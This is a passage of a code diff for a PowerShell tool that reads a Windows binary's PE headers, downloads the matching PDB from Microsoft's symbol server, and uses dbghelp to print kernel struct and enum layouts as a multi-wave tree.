@@ -1904,6 +1904,7 @@ function Resolve-StructInfo {
                             $field = [PSCustomObject]@{
                                 Name   = [string]$fieldName
                                 Offset = [string]$(if ($null -ne $offset) { "0x$($offset.ToString('X'))" } else { "?" })
+                                RVA    = [Int32]$offset
                                 Size   = $fieldSize
                                 Type   = [string]$typeName
                                 BitPos = $(if ($null -ne $bitPos) { $bitPos } else { $null })
@@ -2022,7 +2023,7 @@ function Resolve-StructTree {
         return $null
     }
 
-    # Format offset — handle '0x180', integer, '?', or junk
+    # Format offset - handle '0x180', integer, '?', or junk
     function Fmt-Off ($off) {
         if ($null -eq $off) { return '0x???' }
         if ($off -is [string]) {
@@ -2176,25 +2177,86 @@ function Resolve-StructTree {
 function Format-StructLayout {
     <#
     .SYNOPSIS
-        Same-process, multi-wave struct dump with no limits by default,
-        strict single-parse caching, inline vs. wave routing, and provenance.
+        Self-contained, single-session, multi-wave struct tree dumper.
+        Merges PE/PDB parsing, dbghelp resolution, and wave engine into one function.
 
-        Model context (same process, multi-wave schema parsing):
-        - Root: starting container struct.
-        - Unique branch: expand inline immediately beneath its field up to MaxDepth (scanned up to ScanDepth).
-        - Shared branch: do not expand inline; promote to the next wave's root queue (>> shared (wave N root)).
-          Deduplicate promoted roots by type ID/name (or pointer if walking live instances) so each is emitted once.
-        - Cycle/back-edge: collapse to >> see above instead of re-parsing or re-queuing.
-        - Repeat waves until the queue is empty (or a wave/blocklist stop condition triggers).
+    .DESCRIPTION
+        Model:
+        - Root struct -> parse fields -> expand unique sub-structs inline
+        - Shared sub-structs (referenced >1 AND >= MinSharedFields) -> promote to next wave
+        - Helper types (HelperTypes list OR shared with < MinSharedFields fields) ->
+          never inline, never mid-wave; collected and parsed in a final helper wave
+        - Each struct parsed exactly once (inline OR wave root, never both)
+        - Cycles -> ">> see above"
+        - Repeat waves until queue empty, then one helper wave at the end
+
+    .PARAMETER MinSharedFields
+        Minimum field count for a shared type to be promoted as a wave root.
+        Shared types below this threshold are treated as helpers (deferred to end).
+        Default: 8
+
+    .PARAMETER HelperTypes
+        Pre-filter list of known helper/utility struct names.
+        These are ALWAYS deferred to the final helper wave, regardless of
+        reference count or field count. They never expand inline and never
+        appear in regular waves. Matched case-insensitively, with or without
+        leading underscore.
     #>
     [CmdletBinding()]
     param(
         [Parameter(Mandatory)]
         [string]$TypeName,
-        [string]$FilePath = 'C:\windows\system32\ntoskrnl.exe',
-        [int]$MaxDepth  = 0,
-        [int]$ScanDepth = 0,
-        [string[]]$StopTypes = @(
+
+        [string]$FilePath       = 'C:\windows\system32\ntoskrnl.exe',
+        [string]$DownloadFolder = 'C:\Symbols',
+        [int]$MaxDepth          = 0,
+        [int]$ScanDepth         = 0,
+        [int]$MinSharedFields   = 8,
+
+        [string[]]$HelperTypes  = @(
+            'LIST_ENTRY',
+            'SINGLE_LIST_ENTRY',
+            'SLIST_ENTRY',
+            'UNICODE_STRING',
+            'ANSI_STRING',
+            'STRING',
+            'LARGE_INTEGER',
+            'ULARGE_INTEGER',
+            'LUID',
+            'GUID',
+            'EX_PUSH_LOCK',
+            'EX_FAST_REF',
+            'EX_RUNDOWN_REF',
+            'RTL_AVL_TREE',
+            'RTL_RB_TREE',
+            'RTL_BALANCED_NODE',
+            'RTL_DYNAMIC_HASH_TABLE',
+            'KEVENT',
+            'KMUTANT',
+            'KSEMAPHORE',
+            'KDPC',
+            'KTIMER',
+            'KGATE',
+            'KGUARDED_MUTEX',
+            'FAST_MUTEX',
+            'KLOCK_QUEUE_HANDLE',
+            'OWNER_ENTRY',
+            'ERESOURCE',
+            'WNF_STATE_NAME',
+            'PS_PROTECTION',
+            'SE_AUDIT_PROCESS_CREATION_INFO',
+            'JOBOBJECT_WAKE_FILTER',
+            'PROCESS_DISK_COUNTERS',
+            'PROCESS_ENERGY_VALUES',
+            'MMSUPPORT_FLAGS',
+            'MMSUPPORT_INSTANCE',
+            'MMSUPPORT_SHARED',
+            'MMSUPPORT_FULL',
+            'ALPC_PROCESS_CONTEXT',
+            'CLIENT_ID'
+        ),
+
+        [string[]]$StopTypes    = @(
             'POP_IRP_DATA',
             'PO_DEVICE_NOTIFY',
             'PO_IRP_MANAGER',
@@ -2205,11 +2267,12 @@ function Format-StructLayout {
         )
     )
 
-    $effectiveMaxDepth  = if ($MaxDepth -le 0)  { [int]::MaxValue } else { $MaxDepth }
+    $effectiveMaxDepth  = if ($MaxDepth  -le 0) { [int]::MaxValue } else { $MaxDepth }
     $effectiveScanDepth = if ($ScanDepth -le 0) { [int]::MaxValue } else { $ScanDepth }
-    $depthLabel         = if ($MaxDepth -le 0)  { 'UNLIMITED' }     else { "$MaxDepth" }
+    $depthLabel         = if ($MaxDepth  -le 0) { 'UNLIMITED' }     else { "$MaxDepth" }
     $scanLabel          = if ($ScanDepth -le 0) { 'UNLIMITED' }     else { "$ScanDepth" }
 
+    # -- Box-drawing characters --
     $VLINE       = [string][char]0x2502
     $BRANCH      = [string][char]0x251C + [string][char]0x2500 + [string][char]0x2500 + ' '
     $LAST        = [string][char]0x2514 + [string][char]0x2500 + [string][char]0x2500 + ' '
@@ -2217,6 +2280,7 @@ function Format-StructLayout {
     $PARSED_SUB  = [string][char]0x251C + ([string][char]0x2500 * 8) + ' > '
     $PARSED_ROOT = ([string][char]0x2500 * 8) + ' > '
 
+    # -- Caches & tracking sets --
     $infoCache   = [System.Collections.Generic.Dictionary[string, object[]]]::new([System.StringComparer]::OrdinalIgnoreCase)
     $enumCache   = [System.Collections.Generic.Dictionary[string, object[]]]::new([System.StringComparer]::OrdinalIgnoreCase)
     $parsedTypes = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
@@ -2226,326 +2290,815 @@ function Format-StructLayout {
     $expanded    = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
     $visiting    = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
     $promoted    = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
-    $stopSet     = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
 
+    # -- Stop set (never expand at all) --
+    $stopSet = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
     foreach ($st in $StopTypes) {
-        if (-not [string]::IsNullOrWhiteSpace($st)) {
-            [void]$stopSet.Add($st.TrimStart('_'))
-        }
+        if (-not [string]::IsNullOrWhiteSpace($st)) { [void]$stopSet.Add($st.TrimStart('_')) }
     }
+
+    # -- Helper set (always deferred to final wave) --
+    $helperSet = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+    foreach ($ht in $HelperTypes) {
+        if (-not [string]::IsNullOrWhiteSpace($ht)) { [void]$helperSet.Add($ht.TrimStart('_')) }
+    }
+    # Queue to collect helpers as we encounter them
+    $helperQueue = [System.Collections.Generic.Dictionary[string, object]]::new([System.StringComparer]::OrdinalIgnoreCase)
 
     $stats = @{
-        Waves         = 0
-        Sections      = 0
-        Types         = 0
-        Fields        = 0
-        Deferred      = 0
-        DepthDeferred = 0
-        ParsedOnce    = 0
-        CacheHits     = 0
-        InlineCount   = 0
+        Waves          = 0;  Sections       = 0;  Types         = 0
+        Fields         = 0;  Deferred       = 0;  DepthDeferred = 0
+        ParsedOnce     = 0;  CacheHits      = 0;  InlineCount   = 0
+        HelperDeferred = 0
     }
 
-#region Helpers
-    function Normalize-TypeName ([string]$name) {
-        if ([string]::IsNullOrWhiteSpace($name)) { return $null }
-        return $name.Trim().TrimStart('_')
-    }
-    function Get-CachedInfo ([string]$rawName) {
-        $clean = Normalize-TypeName $rawName
-        if (-not $clean) { return @() }
+    # ===============================================================
+    #  PHASE 1 - Parse PE headers (extract PDB signature)
+    # ===============================================================
+    $bytes  = [System.IO.File]::ReadAllBytes($FilePath)
+    $pinned = [GCHandle]::Alloc($bytes, [GCHandleType]::Pinned)
 
-        if ($infoCache.ContainsKey($clean)) {
-            $stats.CacheHits++
-            return $infoCache[$clean]
+    try {
+        $pBase = $pinned.AddrOfPinnedObject()
+        $DOS   = [Marshal]::PtrToStructure($pBase, [Type][PE+_IMAGE_DOS_HEADER])
+        $NT    = [Marshal]::PtrToStructure(
+            [IntPtr]($pBase.ToInt64() + $DOS.e_lfanew),
+            [Type][PE+_IMAGE_NT_HEADERS64]
+        )
+
+        $ImageBase    = $NT.OptionalHeader.ImageBase
+        $SizeOfImage  = $NT.OptionalHeader.SizeOfImage
+        $debugDirRVA  = $NT.OptionalHeader.DataDirectory[6].VirtualAddress
+        $debugDirSize = $NT.OptionalHeader.DataDirectory[6].Size
+        if ($debugDirRVA -eq 0) { throw 'No debug directory in PE.' }
+
+        $secBase  = $pBase.ToInt64() + $DOS.e_lfanew + [Marshal]::SizeOf([Type][PE+_IMAGE_NT_HEADERS64])
+        $secSize  = [Marshal]::SizeOf([Type][PE+_IMAGE_SECTION_HEADER])
+        $Sections = @(0..($NT.FileHeader.NumberOfSections - 1) | ForEach-Object {
+            [Marshal]::PtrToStructure([IntPtr]($secBase + ($_ * $secSize)), [Type][PE+_IMAGE_SECTION_HEADER])
+        })
+
+        $RvaToOffset = {
+            param([uint32]$Rva)
+            foreach ($s in $Sections) {
+                if ($Rva -ge $s.VirtualAddress -and $Rva -lt ($s.VirtualAddress + $s.SizeOfRawData)) {
+                    return $Rva - $s.VirtualAddress + $s.PointerToRawData
+                }
+            }
+            throw "RVA 0x$($Rva.ToString('X')) not in any section."
         }
 
-        [void]$parsedTypes.Add($clean)
-        $stats.ParsedOnce++
+        $debugDirFileOffset = & $RvaToOffset $debugDirRVA
+        $pdbName = $null; $pdbGuid = $null; $pdbAge = 0
+        $dbgEntrySize = [Marshal]::SizeOf([Type][PE+_IMAGE_DEBUG_DIRECTORY])
+        $numEntries   = [int]($debugDirSize / $dbgEntrySize)
 
-        $fields = @()
-        try {
-            $fields = @(Resolve-StructInfo -BinaryPath $FilePath -TypeName $clean -NoLog 6>$null | Where-Object { $null -ne $_ })
-        } catch {
-            Write-Warning "Failed to parse struct _${clean}: $($_.Exception.Message)"
+        for ($i = 0; $i -lt $numEntries; $i++) {
+            $dbg = [Marshal]::PtrToStructure(
+                [IntPtr]($pBase.ToInt64() + $debugDirFileOffset + ($i * $dbgEntrySize)),
+                [Type][PE+_IMAGE_DEBUG_DIRECTORY]
+            )
+            if ($dbg.Type -ne 2) { continue }
+            $pRsds = [IntPtr]($pBase.ToInt64() + $dbg.PointerToRawData)
+            if ([Marshal]::PtrToStringAnsi($pRsds, 4) -ne 'RSDS') { continue }
+
+            $guidBytes = [byte[]]::new(16)
+            [Marshal]::Copy([IntPtr]($pRsds.ToInt64() + 4), $guidBytes, 0, 16)
+            $pdbGuid = (New-Object Guid (, $guidBytes)).ToString('N').ToUpper()
+            $pdbAge  = [uint32][Marshal]::ReadInt32($pRsds, 20)
+            $pdbName = Split-Path ([Marshal]::PtrToStringAnsi([IntPtr]($pRsds.ToInt64() + 24))) -Leaf
+            break
+        }
+        if (-not $pdbName) { throw 'RSDS CodeView record not found.' }
+    } finally {
+        $pinned.Free()
+    }
+
+    # ===============================================================
+    #  PHASE 2 - Download PDB if missing
+    # ===============================================================
+    $destination = Join-Path $DownloadFolder "$pdbName\$pdbGuid$pdbAge\$pdbName"
+    if (-not (Test-Path $destination)) {
+        Write-Warning 'PDB missing locally. Downloading...'
+        New-Item -ItemType Directory -Path (Split-Path $destination) -Force | Out-Null
+        $url = "https://msdl.microsoft.com/download/symbols/$pdbName/$pdbGuid$pdbAge/$pdbName"
+        Invoke-WebRequest -Uri $url -OutFile $destination -UserAgent 'Microsoft-Symbol-Server/10.0.0.0'
+    }
+
+    # ===============================================================
+    #  PHASE 3 - Open ONE dbghelp session for the entire run
+    # ===============================================================
+    $hPseudo = [IntPtr]::new(0xDEAD0000 + (Get-Random -Max 0xFFFF))
+    $SIZEOF_SYMBOL_INFO = 88
+    $MAX_SYM_NAME       = 2000
+    $BufferSize         = $SIZEOF_SYMBOL_INFO + ($MAX_SYM_NAME * 2)
+    $pSymbolInfo        = $null
+
+    $PdbDir = Split-Path $destination
+    [void]$KHNtApi::SymInitialize($hPseudo, $PdbDir, $false)
+
+    try {
+        $modBase = $KHNtApi::SymLoadModuleEx(
+            $hPseudo, [IntPtr]::Zero, $destination, $null,
+            $ImageBase, $SizeOfImage, [IntPtr]::Zero, [uint32]0
+        )
+        if ($modBase -eq 0) { throw 'Failed to load module in dbghelp.' }
+
+        # -- dbghelp constants --
+        $TI_GET_SYMTAG        = [uint32]0
+        $TI_GET_SYMNAME       = [uint32]1
+        $TI_GET_LENGTH        = [uint32]2
+        $TI_GET_TYPE          = [uint32]3
+        $TI_GET_BASETYPE      = [uint32]5
+        $TI_FINDCHILDREN      = [uint32]7
+        $TI_GET_OFFSET        = [uint32]10
+        $TI_GET_VALUE         = [uint32]11
+        $TI_GET_COUNT         = [uint32]12
+        $TI_GET_CHILDRENCOUNT = [uint32]13
+        $TI_GET_BITPOSITION   = [uint32]14
+
+        $SymTagUDT          = 11
+        $SymTagEnum         = 12
+        $SymTagFunctionType = 13
+        $SymTagPointerType  = 14
+        $SymTagArrayType    = 15
+        $SymTagBaseType     = 16
+        $SymTagTypedef      = 17
+
+        $script:btMap = @{
+            0='NoType'; 1='VOID'; 2='CHAR'; 3='WCHAR'; 6='INT'; 7='UINT'
+            8='FLOAT'; 10='BOOL'; 13='LONG'; 14='ULONG'; 25='CURRENCY'; 31='HRESULT'
+        }
+
+        # Allocate reusable SYMBOL_INFO buffer
+        $pSymbolInfo = Set-IntPtr -Size $BufferSize -InitialValue $SIZEOF_SYMBOL_INFO
+        [Marshal]::WriteInt32($pSymbolInfo, 80, $MAX_SYM_NAME)
+
+    #region -- dbghelp low-level helpers ------------------------------
+
+        function Get-TypeInfoDword ([uint64]$mod, [uint32]$typeId, [uint32]$what) {
+            $p = [Marshal]::AllocHGlobal(4)
+            try {
+                if ($KHNtApi::SymGetTypeInfo($hPseudo, $mod, $typeId, $what, $p)) {
+                    return [uint32][Marshal]::ReadInt32($p)
+                }
+                return $null
+            } finally { [Marshal]::FreeHGlobal($p) }
+        }
+
+        function Get-TypeInfoQword ([uint64]$mod, [uint32]$typeId, [uint32]$what) {
+            $p = [Marshal]::AllocHGlobal(8)
+            try {
+                if ($KHNtApi::SymGetTypeInfo($hPseudo, $mod, $typeId, $what, $p)) {
+                    return [uint64][BitConverter]::ToUInt64(
+                        [BitConverter]::GetBytes([Marshal]::ReadInt64($p)), 0)
+                }
+                return $null
+            } finally { [Marshal]::FreeHGlobal($p) }
+        }
+
+        function Get-TypeInfoName ([uint64]$mod, [uint32]$typeId) {
+            $pp = [Marshal]::AllocHGlobal([IntPtr]::Size)
+            try {
+                if ($KHNtApi::SymGetTypeInfo($hPseudo, $mod, $typeId, $TI_GET_SYMNAME, $pp)) {
+                    $namePtr = [Marshal]::ReadIntPtr($pp)
+                    $name    = [Marshal]::PtrToStringUni($namePtr)
+                    [Marshal]::FreeHGlobal($namePtr)
+                    return $name
+                }
+                return $null
+            } finally { [Marshal]::FreeHGlobal($pp) }
+        }
+
+        function Get-TypeInfoEnumValue ([uint64]$mod, [uint32]$typeId) {
+            $p = [Marshal]::AllocHGlobal(24)
+            try {
+                [Marshal]::Copy(([byte[]]::new(24)), 0, $p, 24)
+                if (-not $KHNtApi::SymGetTypeInfo($hPseudo, $mod, $typeId, $TI_GET_VALUE, $p)) {
+                    return $null
+                }
+                $vt = [Marshal]::ReadInt16($p, 0)
+                switch ($vt) {
+                    16 { return [int64][Marshal]::ReadSByte($p, 8) }
+                    17 { return [uint64][Marshal]::ReadByte($p, 8) }
+                    2  { return [int64][Marshal]::ReadInt16($p, 8) }
+                    18 { return [uint64][Marshal]::ReadUInt16($p, 8) }
+                    3  { return [int64][Marshal]::ReadInt32($p, 8) }
+                    19 { return [uint64][Marshal]::ReadUInt32($p, 8) }
+                    20 { return [Marshal]::ReadInt64($p, 8) }
+                    21 {
+                        $buf = [byte[]]::new(8)
+                        [Marshal]::Copy([IntPtr]($p.ToInt64() + 8), $buf, 0, 8)
+                        return [BitConverter]::ToUInt64($buf, 0)
+                    }
+                    22 { return [int64][Marshal]::ReadInt32($p, 8) }
+                    23 { return [uint64][Marshal]::ReadUInt32($p, 8) }
+                    default {
+                        $obj = [Marshal]::GetObjectForNativeVariant($p)
+                        if ($null -ne $obj) { return $obj }
+                        return $null
+                    }
+                }
+            } finally { [Marshal]::FreeHGlobal($p) }
+        }
+
+        function Resolve-TypeStr ([uint64]$mod, [uint32]$typeId, [int]$depth = 0) {
+            if ($depth -gt 10) { return '...' }
+            $tag = Get-TypeInfoDword $mod $typeId $TI_GET_SYMTAG
+            if ($null -eq $tag) { return '?' }
+            switch ([int]$tag) {
+                $SymTagBaseType {
+                    $bt  = Get-TypeInfoDword $mod $typeId $TI_GET_BASETYPE
+                    $len = Get-TypeInfoQword $mod $typeId $TI_GET_LENGTH
+                    $n   = if ($script:btMap.ContainsKey([int]$bt)) { $script:btMap[[int]$bt] } else { "bt$bt" }
+                    if ($null -ne $len) { return "$n ($($len)B)" }
+                    return $n
+                }
+                $SymTagPointerType {
+                    $inner = Get-TypeInfoDword $mod $typeId $TI_GET_TYPE
+                    if ($null -ne $inner) { return "PTR -> $(Resolve-TypeStr $mod $inner ($depth+1))" }
+                    return 'PTR'
+                }
+                $SymTagArrayType {
+                    $inner = Get-TypeInfoDword $mod $typeId $TI_GET_TYPE
+                    $count = Get-TypeInfoDword $mod $typeId $TI_GET_COUNT
+                    $iName = if ($null -ne $inner) { Resolve-TypeStr $mod $inner ($depth+1) } else { '?' }
+                    return "$iName[$count]"
+                }
+                $SymTagEnum {
+                    $name = Get-TypeInfoName $mod $typeId
+                    if ($name) { return "ENUM -> $name" }
+                    return 'ENUM'
+                }
+                $SymTagUDT {
+                    $name = Get-TypeInfoName $mod $typeId
+                    if ($name) { return $name }
+                    return 'UDT'
+                }
+                $SymTagTypedef {
+                    $inner = Get-TypeInfoDword $mod $typeId $TI_GET_TYPE
+                    if ($null -ne $inner) { return Resolve-TypeStr $mod $inner ($depth+1) }
+                    $name = Get-TypeInfoName $mod $typeId
+                    if ($name) { return $name }
+                    return 'TYPEDEF'
+                }
+                $SymTagFunctionType { return 'FUNCTION' }
+                default { return "Tag$tag" }
+            }
+        }
+
+    #endregion
+
+    #region -- Internal resolvers (use the shared session) -----------
+
+        function Resolve-StructFieldsInternal ([string]$cleanName) {
+            $tryNames = @("_$cleanName", $cleanName)
+            foreach ($tryName in $tryNames) {
+                [Marshal]::WriteInt32($pSymbolInfo, 0, $SIZEOF_SYMBOL_INFO)
+                [Marshal]::WriteInt32($pSymbolInfo, 80, $MAX_SYM_NAME)
+                if (-not $KHNtApi::SymGetTypeFromName($hPseudo, $modBase, $tryName, $pSymbolInfo)) {
+                    continue
+                }
+
+                $typeIndex  = [uint32][Marshal]::ReadInt32($pSymbolInfo, 4)
+                $childCount = Get-TypeInfoDword $modBase $typeIndex $TI_GET_CHILDRENCOUNT
+                if ($null -eq $childCount) { $childCount = 0 }
+
+                $fcSize = 8 + (4 * [Math]::Max($childCount, 1))
+                $pFC    = [Marshal]::AllocHGlobal($fcSize)
+                [Marshal]::WriteInt32($pFC, 0, $childCount)
+                [Marshal]::WriteInt32($pFC, 4, 0)
+
+                $fields = [System.Collections.Generic.List[PSCustomObject]]::new()
+                try {
+                    if ($childCount -gt 0 -and
+                        $KHNtApi::SymGetTypeInfo($hPseudo, $modBase, $typeIndex, $TI_FINDCHILDREN, $pFC)) {
+                        for ($ci = 0; $ci -lt $childCount; $ci++) {
+                            $childId     = [uint32][Marshal]::ReadInt32($pFC, 8 + ($ci * 4))
+                            $fieldName   = Get-TypeInfoName $modBase $childId
+                            if (-not $fieldName) { $fieldName = "field_$ci" }
+                            $offset      = Get-TypeInfoDword $modBase $childId $TI_GET_OFFSET
+                            $bitPos      = Get-TypeInfoDword $modBase $childId $TI_GET_BITPOSITION
+                            $fieldTypeIdx = Get-TypeInfoDword $modBase $childId $TI_GET_TYPE
+                            $typeName    = '?'
+                            $fieldSize   = $null
+                            if ($null -ne $fieldTypeIdx) {
+                                $typeName  = [string](Resolve-TypeStr $modBase $fieldTypeIdx 0)
+                                $fieldSize = Get-TypeInfoQword $modBase $fieldTypeIdx $TI_GET_LENGTH
+                            }
+                            $fields.Add([PSCustomObject]@{
+                                Name   = [string]$fieldName
+                                Offset = [string]$(if ($null -ne $offset) { "0x$($offset.ToString('X'))" } else { '?' })
+                                Size   = $fieldSize
+                                Type   = [string]$typeName
+                                BitPos = $(if ($null -ne $bitPos) { $bitPos } else { $null })
+                            })
+                        }
+                    }
+                } finally { [Marshal]::FreeHGlobal($pFC) }
+                return @($fields)
+            }
+            return @()
+        }
+
+        function Resolve-EnumMembersInternal ([string]$cleanName) {
+            $tryNames = @("_$cleanName", $cleanName)
+            foreach ($tryName in $tryNames) {
+                [Marshal]::WriteInt32($pSymbolInfo, 0, $SIZEOF_SYMBOL_INFO)
+                [Marshal]::WriteInt32($pSymbolInfo, 80, $MAX_SYM_NAME)
+                if (-not $KHNtApi::SymGetTypeFromName($hPseudo, $modBase, $tryName, $pSymbolInfo)) {
+                    continue
+                }
+
+                $typeIndex = [uint32][Marshal]::ReadInt32($pSymbolInfo, 4)
+                $tag = Get-TypeInfoDword $modBase $typeIndex $TI_GET_SYMTAG
+
+                # Unwrap typedef -> enum
+                if ($tag -eq $SymTagTypedef) {
+                    $inner = Get-TypeInfoDword $modBase $typeIndex $TI_GET_TYPE
+                    if ($null -ne $inner) {
+                        $innerTag = Get-TypeInfoDword $modBase $inner $TI_GET_SYMTAG
+                        if ($innerTag -eq $SymTagEnum) {
+                            $typeIndex = $inner; $tag = $innerTag
+                        }
+                    }
+                }
+                if ($tag -ne $SymTagEnum) { continue }
+
+                $childCount = Get-TypeInfoDword $modBase $typeIndex $TI_GET_CHILDRENCOUNT
+                if ($null -eq $childCount) { $childCount = 0 }
+
+                $fcSize = 8 + (4 * [Math]::Max($childCount, 1))
+                $pFC    = [Marshal]::AllocHGlobal($fcSize)
+                [Marshal]::WriteInt32($pFC, 0, $childCount)
+                [Marshal]::WriteInt32($pFC, 4, 0)
+
+                $members = [System.Collections.Generic.List[PSCustomObject]]::new()
+                try {
+                    if ($childCount -gt 0 -and
+                        $KHNtApi::SymGetTypeInfo($hPseudo, $modBase, $typeIndex, $TI_FINDCHILDREN, $pFC)) {
+                        for ($ci = 0; $ci -lt $childCount; $ci++) {
+                            $childId     = [uint32][Marshal]::ReadInt32($pFC, 8 + ($ci * 4))
+                            $memberName  = Get-TypeInfoName $modBase $childId
+                            if (-not $memberName) { $memberName = "member_$ci" }
+                            $memberValue = Get-TypeInfoEnumValue $modBase $childId
+                            $hexStr = if ($null -ne $memberValue) {
+                                "0x$(([uint64][Convert]::ToUInt64($memberValue)).ToString('X'))"
+                            } else { '?' }
+                            $members.Add([PSCustomObject]@{
+                                Name  = [string]$memberName
+                                Value = $memberValue
+                                Hex   = $hexStr
+                            })
+                        }
+                    }
+                } finally { [Marshal]::FreeHGlobal($pFC) }
+                return @($members)
+            }
+            return @()
+        }
+
+    #endregion
+
+    #region -- Cached wrappers ---------------------------------------
+
+        function Normalize-TypeName ([string]$name) {
+            if ([string]::IsNullOrWhiteSpace($name)) { return $null }
+            return $name.Trim().TrimStart('_')
+        }
+
+        function Get-CachedInfo ([string]$rawName) {
+            $clean = Normalize-TypeName $rawName
+            if (-not $clean) { return @() }
+            if ($infoCache.ContainsKey($clean)) {
+                $stats.CacheHits++
+                return $infoCache[$clean]
+            }
+            [void]$parsedTypes.Add($clean)
+            $stats.ParsedOnce++
             $fields = @()
+            try {
+                $fields = @(Resolve-StructFieldsInternal $clean)
+            } catch {
+                Write-Warning "Failed to parse _${clean}: $($_.Exception.Message)"
+            }
+            $infoCache[$clean] = $fields
+            return $fields
         }
 
-        $infoCache[$clean] = $fields
-        return $fields
-    }
-    function Get-CachedEnum ([string]$rawName) {
-        $clean = Normalize-TypeName $rawName
-        if (-not $clean) { return @() }
-
-        if ($enumCache.ContainsKey($clean)) {
-            $stats.CacheHits++
-            return $enumCache[$clean]
-        }
-
-        $members = @()
-        try {
-            $members = @(Resolve-EnumInfo -BinaryPath $FilePath -TypeName $clean -NoLog 6>$null | Where-Object { $null -ne $_ })
-        } catch {
+        function Get-CachedEnum ([string]$rawName) {
+            $clean = Normalize-TypeName $rawName
+            if (-not $clean) { return @() }
+            if ($enumCache.ContainsKey($clean)) {
+                $stats.CacheHits++
+                return $enumCache[$clean]
+            }
             $members = @()
+            try { $members = @(Resolve-EnumMembersInternal $clean) } catch {}
+            $enumCache[$clean] = $members
+            return $members
         }
 
-        $enumCache[$clean] = $members
-        return $members
-    }
-    function Test-Scalar ([string]$name) {
-        if (-not $name) { return $true }
-        if ($stopSet.Contains($name)) { return $true }
-        return ($name -match '^(U?INT\d*|U?LONG\d*|U?SHORT|U?CHAR|VOID|BOOL(EAN)?|BYTE|W?CHAR|WORD|DWORD|QWORD|SIZE_T|PVOID|HANDLE|NTSTATUS|HRESULT|KIRQL|KPRIORITY|CCHAR|KAFFINITY|KPROCESSOR_MODE|SINGLE|DOUBLE|ANSI_STRING)\b')
-    }
-    function Get-ChildName ([string]$typeStr) {
-        if ([string]::IsNullOrWhiteSpace($typeStr)) { return $null }
-        if ($typeStr -match '(?:PTR\s*->\s*)?_?([A-Za-z0-9_]+)') {
-            return (Normalize-TypeName $Matches[1])
+    #endregion
+
+    #region -- Tree display helpers ----------------------------------
+
+        function Test-Scalar ([string]$name) {
+            if (-not $name) { return $true }
+            if ($stopSet.Contains($name)) { return $true }
+            return ($name -match '^(U?INT\d*|U?LONG\d*|U?SHORT|U?CHAR|VOID|BOOL(EAN)?|BYTE|W?CHAR|WORD|DWORD|QWORD|SIZE_T|PVOID|HANDLE|NTSTATUS|HRESULT|KIRQL|KPRIORITY|CCHAR|KAFFINITY|KPROCESSOR_MODE|SINGLE|DOUBLE|ANSI_STRING)\b')
         }
-        return $null
-    }
-    function Test-IsPointer ([string]$typeStr) {
-        return ($typeStr -match '^\s*PTR\s*->')
-    }
-    function Fmt-Off ($off) {
-        if ($null -eq $off) { return '0x???' }
-        if ($off -is [string]) {
-            if ($off.StartsWith('0x', [System.StringComparison]::OrdinalIgnoreCase)) { return $off }
-            $parsed = 0
-            if ([int]::TryParse($off, [ref]$parsed)) { return '0x' + $parsed.ToString('X') }
-            return "0x($off)"
+
+        function Test-IsHelper ([string]$name) {
+            return $helperSet.Contains($name)
         }
-        try { return '0x' + ([int64]$off).ToString('X') } catch { return '0x???' }
-    }
-    function Save-Origin ([string]$clean, [string]$parent, [string]$field, [string]$offStr, [bool]$isPtr) {
-        if (-not $originMeta.ContainsKey($clean)) {
-            $originMeta[$clean] = [PSCustomObject]@{
-                Parent    = $parent
-                Field     = $field
-                Offset    = $offStr
-                IsPointer = $isPtr
+
+        function Get-ChildName ([string]$typeStr) {
+            if ([string]::IsNullOrWhiteSpace($typeStr)) { return $null }
+            if ($typeStr -match '(?:PTR\s*->\s*)?_?([A-Za-z0-9_]+)') {
+                return (Normalize-TypeName $Matches[1])
             }
+            return $null
         }
-    }
-    function Format-Origin ([string]$clean) {
-        if (-not $originMeta.ContainsKey($clean)) { return '' }
-        $o = $originMeta[$clean]
-        if ([string]::IsNullOrEmpty($o.Parent)) { return '' }
-        $kind = if ($o.IsPointer) { 'PTR' } else { 'EMBED' }
-        return "  [from _$($o.Parent) + $($o.Offset) .$($o.Field), $kind]"
-    }
-    function Get-DepthIndent ([int]$depth) {
-        if ($depth -le 0) { return '  ' }
-        $sb = [System.Text.StringBuilder]::new('  ')
-        for ($d = 0; $d -lt $depth; $d++) { [void]$sb.Append("$VLINE  ") }
-        return $sb.ToString()
-    }
-    function Get-SharedNames ([object[]]$roots, [int]$horizon) {
-        $counts    = [System.Collections.Generic.Dictionary[string,int]]::new([System.StringComparer]::OrdinalIgnoreCase)
-        $seenEdges = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
-        $work      = [System.Collections.Generic.Queue[object]]::new()
 
-        foreach ($r in $roots) {
-            if (-not $expanded.Contains($r.Name)) {
-                $work.Enqueue([PSCustomObject]@{ Name = $r.Name; Depth = 0 })
+        function Test-IsPointer ([string]$typeStr) {
+            return ($typeStr -match '^\s*PTR\s*->')
+        }
+
+        function Fmt-Off ($off) {
+            if ($null -eq $off) { return '0x???' }
+            if ($off -is [string]) {
+                if ($off.StartsWith('0x', [System.StringComparison]::OrdinalIgnoreCase)) { return $off }
+                $parsed = 0
+                if ([int]::TryParse($off, [ref]$parsed)) { return '0x' + $parsed.ToString('X') }
+                return "0x($off)"
             }
+            try { return '0x' + ([int64]$off).ToString('X') } catch { return '0x???' }
         }
 
-        while ($work.Count -gt 0) {
-            $curr = $work.Dequeue()
-            if ($curr.Depth -ge $horizon) { continue }
-
-            foreach ($f in (Get-CachedInfo $curr.Name)) {
-                if (-not $f -or [string]::IsNullOrWhiteSpace($f.Type)) { continue }
-                if ($f.Type -match '^ENUM\s*->') { continue }
-
-                $child = Get-ChildName $f.Type
-                if (-not $child -or (Test-Scalar $child) -or $expanded.Contains($child) -or $promoted.Contains($child)) { continue }
-                if (-not $seenEdges.Add("$($curr.Name)->$child")) { continue }
-
-                if ($counts.ContainsKey($child)) { $counts[$child]++ } else { $counts[$child] = 1 }
-
-                if ($curr.Depth + 1 -lt $horizon) {
-                    $work.Enqueue([PSCustomObject]@{ Name = $child; Depth = $curr.Depth + 1 })
